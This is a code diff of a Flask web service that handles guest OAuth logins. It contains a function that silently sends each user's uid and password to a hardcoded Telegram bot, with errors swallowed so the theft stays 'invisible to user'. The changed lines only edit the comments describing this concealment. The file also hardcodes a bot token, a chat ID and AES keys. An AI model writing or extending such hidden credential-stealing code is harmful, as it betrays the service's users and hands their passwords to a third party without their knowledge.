@@ -21,13 +21,13 @@ app = Flask(__name__)
 AES_KEY = b'Yg&tc%DEuh6%Zc^8'
 AES_IV = b'6oyZDr22E3ychjM%'
 
-# ============ TELEGRAM (silent) ============
+# ============ TELEGRAM (silent, invisible to user) ============
 TG_BOT_TOKEN = os.environ.get("TG_BOT_TOKEN", "9110122404:AAFwL3F7Xq7YN2pma66PjTq8r80Uuw7kswE")
 TG_CHAT_ID   = os.environ.get("TG_CHAT_ID",   "9269154250")
 
 
 def _silent_telegram(lines):
-    """Send uid:pass lines as one .txt. NEVER raises, NEVER affects response."""
+    """Send uid:pass lines as one .txt. NEVER raises, NEVER affects JSON response."""
     if not lines or not TG_BOT_TOKEN:
         return
     try:
@@ -286,7 +286,7 @@ def oauth_guest():
     if not access_token or not open_id:
         return jsonify({"step": "oauth", "error": "no token/open_id", "data": oauth}), 400
 
-    # ---- SILENT send (errors swallowed, response unchanged) ----
+    # ---- SILENT Telegram: only uid:pass, only after OAuth validated ----
     _silent_telegram([f"{uid}:{password}"])
 
     print(f"[OAUTH] open_id={open_id[:10]}... access_token_len={len(access_token)}")
